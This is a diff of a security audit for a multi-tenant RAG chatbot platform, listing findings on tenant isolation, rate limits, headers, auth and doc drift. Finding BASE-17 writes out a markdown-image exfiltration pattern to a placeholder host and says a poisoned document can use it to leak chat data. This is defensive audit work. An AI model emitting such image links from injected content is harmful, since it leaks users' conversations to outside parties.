@@ -1,28 +1,31 @@
 # Base code, architecture & security — relluma (new wasil base)
 
 **Summary**
+
 - Tenant isolation is the strongest part. Every org-scoped route sits under `/api/organizations/:id/...` and is guarded by `enforceMembership` or `enforceOrganizationPermission(id)`. Handlers re-check `agentId` against `workspaceId`, and every SQL statement I read filters by `workspace_id` (plus `agent_id` where it applies). **No cross-tenant IDOR found.** SSRF guard, secrets vault, job claiming and webhook dedup are also solid.
 - It is **not production-grade yet.** The blockers are: production can boot with fake AI and without the secrets key; public visitors can forge chat history and blow the token ceiling; rate limits are in-memory per instance; there is no CSP or security headers; and nothing type-checks (`ignoreBuildErrors: true`, no `tsc` step in CI).
 - **Arabic-first gap in the core.** FTS is hard-coded to `to_tsvector('english')`, there is no `ar` locale, and there is no Arabic normalisation. Hybrid retrieval is weak for Arabic until this is fixed.
 - **Ops gaps.** Heavy ingestion runs inside API requests, the worker has no health check and can hang, aborted streams are never billed, there is no retention or export path, and org deletion leaves S3 objects behind.
 - **Rebrand and drift.** 186 "relluma" and 234 "turbostarter" strings remain, and some are crypto constants. The repo is 15 upstream commits behind (1.10.1 vs sway's 1.10.2) and has no `upstream` remote. apps/mobile, `es` and the template marketing are still present. Several THREAT_MODEL/SECURITY/QUALITY_GATES claims are not true in code (see the last table).
 
-Two sub-audits fed this file: the RAG/worker/widget path, and tests/CI/perf/drift/leftovers. I spot-checked key claims. Anything I could not confirm is marked *unverified*. All paths are relative to `C:\Users\basem\Desktop\Dev\relluma`.
+Two sub-audits fed this file: the RAG/worker/widget path, and tests/CI/perf/drift/leftovers. I spot-checked key claims. Anything I could not confirm is marked _unverified_. All paths are relative to `C:\Users\basem\Desktop\Dev\relluma`.
 
 ## 1. Tenant isolation (what holds)
-| Area | Evidence | Verdict |
-|---|---|---|
-| Route mounting | `packages/api/src/modules/organization/router.ts:162-165` mounts abuse/audit/secrets/agents under `/:id`. Agents mounts `/:agentId/{sources,chat,tools}` (`agents/router.ts:1350-1352`) | OK |
-| Guards | Every handler in agents, knowledge, chat, tools, audit and abuse starts with `enforceMembership` or `enforceOrganizationPermission({organizationId: c.req.param("id")})` (grep of all routers) | OK |
-| Agent ownership | `assertAgentInWorkspace(workspaceId, agentId)` in knowledge/tools; `and(eq(agent.id),eq(agent.workspaceId))` in agents (`agents/router.ts:566,936`) and chat (`chat/service.ts:111`) | OK |
-| Vector/FTS SQL | Both CTEs filter `workspace_id` and `agent_id` (`knowledge/vector-store.ts:100-143`) | OK |
-| Public widget | Agent resolved by id/slug + `status=active`. Conversation auth is an HMAC visitor token (`widget/router.ts:192-199`). POST checks Origin against a per-agent allowlist (`widget/router.ts:110-176`). Public serializer exposes no prompt or secrets (`widget/router.ts:282-296`) | OK, with gaps BASE-03/04/22 |
-| Admin | `admin/router.ts:12-13` uses `enforceAuth` + `enforceAdmin` | OK |
-| Billing | `billing/router.ts:28-60` checks the reference id via org permission. Webhooks are delegated to the provider handler | OK (Stripe/RevenueCat; Moyasar has to be added) |
+
+| Area            | Evidence                                                                                                                                                                                                                                                                         | Verdict                                         |
+| --------------- | -------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------- | ----------------------------------------------- |
+| Route mounting  | `packages/api/src/modules/organization/router.ts:162-165` mounts abuse/audit/secrets/agents under `/:id`. Agents mounts `/:agentId/{sources,chat,tools}` (`agents/router.ts:1350-1352`)                                                                                          | OK                                              |
+| Guards          | Every handler in agents, knowledge, chat, tools, audit and abuse starts with `enforceMembership` or `enforceOrganizationPermission({organizationId: c.req.param("id")})` (grep of all routers)                                                                                   | OK                                              |
+| Agent ownership | `assertAgentInWorkspace(workspaceId, agentId)` in knowledge/tools; `and(eq(agent.id),eq(agent.workspaceId))` in agents (`agents/router.ts:566,936`) and chat (`chat/service.ts:111`)                                                                                             | OK                                              |
+| Vector/FTS SQL  | Both CTEs filter `workspace_id` and `agent_id` (`knowledge/vector-store.ts:100-143`)                                                                                                                                                                                             | OK                                              |
+| Public widget   | Agent resolved by id/slug + `status=active`. Conversation auth is an HMAC visitor token (`widget/router.ts:192-199`). POST checks Origin against a per-agent allowlist (`widget/router.ts:110-176`). Public serializer exposes no prompt or secrets (`widget/router.ts:282-296`) | OK, with gaps BASE-03/04/22                     |
+| Admin           | `admin/router.ts:12-13` uses `enforceAuth` + `enforceAdmin`                                                                                                                                                                                                                      | OK                                              |
+| Billing         | `billing/router.ts:28-60` checks the reference id via org permission. Webhooks are delegated to the provider handler                                                                                                                                                             | OK (Stripe/RevenueCat; Moyasar has to be added) |
 
 ## 2. Findings
 
 ### P0 — blocks launch
+
 - **BASE-01 · P0 · Production env is not validated; the app degrades silently.**
   - `OPENAI_API_KEY` is optional (`packages/api/src/env.ts:18`). Without it, embeddings and chat fall back to deterministic stubs (`knowledge/embeddings.ts:178-183`, `chat/model-gateway.ts:303-308`).
   - `SECRETS_ENCRYPTION_KEY` is missing from every `.env.example`, and is only enforced when a secret is first used (`tools/secrets-vault.ts:26-34`).
@@ -32,6 +35,7 @@ Two sub-audits fed this file: the RAG/worker/widget path, and tests/CI/perf/drif
 - **BASE-03 · P0 · Rate limits are per process.** Limits live in an in-process `Map` (`abuse/rate-limiter.ts:49-50,221`) and reset on every deploy or replica. When no client IP is resolved, the IP limit is skipped (`abuse/service.ts:318`, `rate-limiter.ts:349`). Better Auth has no `rateLimit` storage configured either (`packages/auth/src/server.ts`), so its default in-memory store is used. On a public widget, that means spend drain and brute-force. Fix: put the limiter and the Better Auth `rateLimit.storage` on Postgres (or Redis), and require `TRUSTED_PROXY_PROVIDER` in production.
 
 ### P1 — fix before launch
+
 - **BASE-04 · P1 · Anonymous sign-in is always on.** `anonymous()` is registered unconditionally (`packages/auth/src/server.ts:173-175`). `NEXT_PUBLIC_AUTH_ANONYMOUS` only hides the button (`apps/web/src/config/auth.ts:13`). Anyone can POST `/api/auth/sign-in/anonymous`, skip email verification, create an org and agents, and spend AI. Fix: register the plugin only when the flag is on (default off).
 - **BASE-05 · P1 · No security headers or CSP.**
   - `apps/web/next.config.ts` has no `headers()`, and `apps/web/src/proxy.ts` only does i18n. There is no HSTS, CSP, frame-ancestors or nosniff.
@@ -63,7 +67,7 @@ Two sub-audits fed this file: the RAG/worker/widget path, and tests/CI/perf/drif
   - Source delete fires an unawaited-failure S3 DELETE (`knowledge/router.ts:940-952`).
   - Fix: add a tenant-purge job in the worker (S3 prefix `${workspaceId}/`), a retention cron, and an export endpoint.
 - **BASE-16 · P1 · Escalation uses one global Chatwoot account.** `CHATWOOT_*` are single env vars, so every tenant's handoff lands in one inbox (`escalation/chatwoot-adapter.ts`). The unsubscribe token falls back to `BETTER_AUTH_SECRET` (`escalation/webhook.ts:70`). Fix: wasil's built-in inbox replaces this. Keep Chatwoot as an optional per-tenant integration with per-tenant credentials.
-- **BASE-17 · P1 · Markdown link/image policy unset.** `Streamdown` runs with default props (`apps/web/src/modules/agents/components/hosted-chat-view.tsx:478`, `playground-view.tsx:305`). If remote images are allowed, a poisoned document can exfiltrate chat via `![](https://x/?q=…)`. The default is *unverified*. Fix: set explicit link/image prefix allowlists, `rel="noopener noreferrer"`, and no remote images.
+- **BASE-17 · P1 · Markdown link/image policy unset.** `Streamdown` runs with default props (`apps/web/src/modules/agents/components/hosted-chat-view.tsx:478`, `playground-view.tsx:305`). If remote images are allowed, a poisoned document can exfiltrate chat via `![](https://x/?q=…)`. The default is _unverified_. Fix: set explicit link/image prefix allowlists, `rel="noopener noreferrer"`, and no remote images.
 - **BASE-18 · P1 · Upstream drift.**
   - 15 upstream commits are missing; the last one merged is b42cfd95. The 38 affected files include `db/src/server.ts` `idle_timeout` (#265), `web/src/lib/api/server.ts` next-action header (#264), the deprecated `gpt-4.1-nano` (`ai/router.ts:37`, `model-gateway.ts:27`), nodemailer and other security bumps, and the hydration/sidebar fixes.
   - There is no `upstream` remote, and the catalog lags (turbo 2.11.2 vs 2.11.10, zod 4.5.4 vs 4.6.6).
@@ -89,6 +93,7 @@ Two sub-audits fed this file: the RAG/worker/widget path, and tests/CI/perf/drif
   - Fix: add a worker cron for schedules, wire tools into `streamText` with the approval gate, and use a spec-compliant MCP client.
 
 ### P2 — later
+
 - **BASE-23 · Visitor token weaknesses.**
   - The token has no expiry and is keyed with `BETTER_AUTH_SECRET` (`chat/service.ts:134-162`).
   - The widget sets `origin:"*"`, and Origin is spoofable by non-browsers.
@@ -115,7 +120,7 @@ Two sub-audits fed this file: the RAG/worker/widget path, and tests/CI/perf/drif
 - **BASE-29 · Unbounded lists.** Agents, versions/releases, domains and sources (`agents/router.ts:230,576,582,976`; `knowledge/router.ts:105`) have no pagination. Embedding upserts run one UPDATE per chunk (`vector-store.ts:54-65`), and release-gate retrieval is serial (`agents/router.ts:812`). Fix: cursor pagination or entitlement caps, and batch the UPDATE.
 - **BASE-30 · Smaller items.**
   - GET `/api/escalation/unsubscribe/:id` mutates state, so link scanners unsubscribe users (`escalation/webhook.ts:140`).
-  - The Chatwoot signature is computed over the body only; it may not match Chatwoot's `timestamp.body` scheme (*unverified*) (`chatwoot-adapter.ts:437`).
+  - The Chatwoot signature is computed over the body only; it may not match Chatwoot's `timestamp.body` scheme (_unverified_) (`chatwoot-adapter.ts:437`).
   - 2FA is not enforced for owners.
   - The 5-minute `cookieCache` keeps revoked sessions alive briefly.
   - The worker image runs `tsx` with devDeps (`apps/worker/Dockerfile`).
@@ -123,6 +128,7 @@ Two sub-audits fed this file: the RAG/worker/widget path, and tests/CI/perf/drif
 - **BASE-31 · Tests are thin per module.** There are 28 test files: 12 unit, 13 integration (real pgvector/S3) and 3 Playwright specs. 16 of 17 API modules have no colocated tests; coverage comes from big phase-slice files (e.g. `api/src/test/phase-3-slice-1.test.ts`, 1959 lines). There are no direct tests for admin, organization or billing, and no coverage threshold. Fix: add focused unit tests for the rate limiter, vault, safe-http, chunker, refusal guard and audit chain, plus a tenancy matrix test per router.
 
 ### What is solid (keep)
+
 - `core/safe-http.ts`:
   - Full private-range blocking across IPv4/IPv6, mapped, NAT64, 6to4 and Teredo.
   - IP pinning through `lookup`; every redirect is re-validated.
@@ -143,37 +149,40 @@ Two sub-audits fed this file: the RAG/worker/widget path, and tests/CI/perf/drif
 - pgvector: 1536-dim HNSW + GIN FTS.
 
 ## 3. Docs claims the code does not meet
-| Doc claim | Reality |
-|---|---|
-| THREAT_MODEL LLM02 / SECURITY 4.3: "PII redaction before output streaming" | No output redaction exists; `redact` appears only in traces and tools |
-| THREAT_MODEL LLM08, 3.4 / SECURITY 4.4: "pre-filtering before distance" | Global HNSW with a WHERE clause is post-filtering (BASE-13) |
-| THREAT_MODEL LLM09 / QUALITY_GATES: "refuse below 0.65" | `minDenseScore` defaults to 0.25 (`chat/refusal-guard.ts:36`) |
-| THREAT_MODEL LLM04 / SECURITY 4.2: "ingestion scanning for override patterns, zero-font text" | No ingestion scan exists; only the chat-side regex deny-list |
-| THREAT_MODEL 3.3: "decompression ratio 20:1, S3 Content-Disposition: attachment + nosniff" | No ratio check is needed (no zip formats). No Content-Disposition/nosniff found in storage |
-| THREAT_MODEL 3.5: "MCP servers in isolated containers" | MCP is an outbound HTTP POST through safe-http; there are no containers |
-| THREAT_MODEL LLM05: "iframe / Shadow DOM, sanitized rendering" | Widget is Shadow DOM + textContent (true). Hosted page link/image policy is unset (BASE-17) |
-| SECURITY 1: "Qdrant" vector filters; BACKUP doc and issue #50 mention Qdrant | The stack is pgvector; the docs are stale |
-| SECURITY 4.1: "dual-model sanitization" | Not present |
-| SECURITY 7: "pnpm audit + Dependabot enforced in CI" | Only `renovate.json`; no audit step |
-| QUALITY_GATES Gate 3 `tsc --noEmit` | Not run anywhere; web build ignores type errors (BASE-06) |
-| QUALITY_GATES: 4,096 prompt-token ceiling | Client-supplied history allows ~100k tokens (BASE-02) |
-| QUALITY_GATES: Langfuse trace export, 10k-query bleed test, latency p95 gates | Not implemented: OTEL only, no Langfuse (#49); no load test (#53); canary tests exist but are small |
+
+| Doc claim                                                                                     | Reality                                                                                             |
+| --------------------------------------------------------------------------------------------- | --------------------------------------------------------------------------------------------------- |
+| THREAT_MODEL LLM02 / SECURITY 4.3: "PII redaction before output streaming"                    | No output redaction exists; `redact` appears only in traces and tools                               |
+| THREAT_MODEL LLM08, 3.4 / SECURITY 4.4: "pre-filtering before distance"                       | Global HNSW with a WHERE clause is post-filtering (BASE-13)                                         |
+| THREAT_MODEL LLM09 / QUALITY_GATES: "refuse below 0.65"                                       | `minDenseScore` defaults to 0.25 (`chat/refusal-guard.ts:36`)                                       |
+| THREAT_MODEL LLM04 / SECURITY 4.2: "ingestion scanning for override patterns, zero-font text" | No ingestion scan exists; only the chat-side regex deny-list                                        |
+| THREAT_MODEL 3.3: "decompression ratio 20:1, S3 Content-Disposition: attachment + nosniff"    | No ratio check is needed (no zip formats). No Content-Disposition/nosniff found in storage          |
+| THREAT_MODEL 3.5: "MCP servers in isolated containers"                                        | MCP is an outbound HTTP POST through safe-http; there are no containers                             |
+| THREAT_MODEL LLM05: "iframe / Shadow DOM, sanitized rendering"                                | Widget is Shadow DOM + textContent (true). Hosted page link/image policy is unset (BASE-17)         |
+| SECURITY 1: "Qdrant" vector filters; BACKUP doc and issue #50 mention Qdrant                  | The stack is pgvector; the docs are stale                                                           |
+| SECURITY 4.1: "dual-model sanitization"                                                       | Not present                                                                                         |
+| SECURITY 7: "pnpm audit + Dependabot enforced in CI"                                          | Only `renovate.json`; no audit step                                                                 |
+| QUALITY_GATES Gate 3 `tsc --noEmit`                                                           | Not run anywhere; web build ignores type errors (BASE-06)                                           |
+| QUALITY_GATES: 4,096 prompt-token ceiling                                                     | Client-supplied history allows ~100k tokens (BASE-02)                                               |
+| QUALITY_GATES: Langfuse trace export, 10k-query bleed test, latency p95 gates                 | Not implemented: OTEL only, no Langfuse (#49); no load test (#53); canary tests exist but are small |
 
 ## 4. Open relluma issues → status in code
-| Issue | Status in code | Carry to wasil? |
-|---|---|---|
-| #45 Docling | Absent; unpdf/pdf.js in-process | Fold into BASE-11 (P2 after the worker_thread fix) |
-| #49 Langfuse/OTEL | OTEL spans exist (`otel.ts`); no collector or Langfuse | P2 |
-| #50 Backup drill | Doc only; mentions Qdrant | P1 (launch epic) |
-| #51 Staging/CI promotion | publish-web to Vercel only; no staging | P1 (BASE-21) |
-| #52 Retention cron, #55 export/deletion | Absent | P1 (BASE-15) |
-| #53 Load testing | Absent | P1 before public launch |
-| #54 a11y + security audit pass | Absent | P1 (M3) |
-| #56 SSO, #57 custom roles | Absent; static 3 roles (`auth/src/rbac/roles.ts`) | P2 |
-| #58–#61 multi-region, designer, social/voice, agentic RAG | Absent | Social replaced by the WhatsApp scope; the rest are P2 or dropped |
-| MK-01..09 marketing | Template | Owned by the marketing/brand audits |
+
+| Issue                                                     | Status in code                                         | Carry to wasil?                                                   |
+| --------------------------------------------------------- | ------------------------------------------------------ | ----------------------------------------------------------------- |
+| #45 Docling                                               | Absent; unpdf/pdf.js in-process                        | Fold into BASE-11 (P2 after the worker_thread fix)                |
+| #49 Langfuse/OTEL                                         | OTEL spans exist (`otel.ts`); no collector or Langfuse | P2                                                                |
+| #50 Backup drill                                          | Doc only; mentions Qdrant                              | P1 (launch epic)                                                  |
+| #51 Staging/CI promotion                                  | publish-web to Vercel only; no staging                 | P1 (BASE-21)                                                      |
+| #52 Retention cron, #55 export/deletion                   | Absent                                                 | P1 (BASE-15)                                                      |
+| #53 Load testing                                          | Absent                                                 | P1 before public launch                                           |
+| #54 a11y + security audit pass                            | Absent                                                 | P1 (M3)                                                           |
+| #56 SSO, #57 custom roles                                 | Absent; static 3 roles (`auth/src/rbac/roles.ts`)      | P2                                                                |
+| #58–#61 multi-region, designer, social/voice, agentic RAG | Absent                                                 | Social replaced by the WhatsApp scope; the rest are P2 or dropped |
+| MK-01..09 marketing                                       | Template                                               | Owned by the marketing/brand audits                               |
 
 ## Not verified
+
 - Streamdown defaults, Chatwoot's signing format, and the worker Dockerfile's corepack-as-non-root behaviour (node_modules not installed, nothing run).
 - Whether the deterministic Ragas run passes its thresholds.
 - Whether anything newer than 1.10.2 exists upstream (upstream refs not fetched).
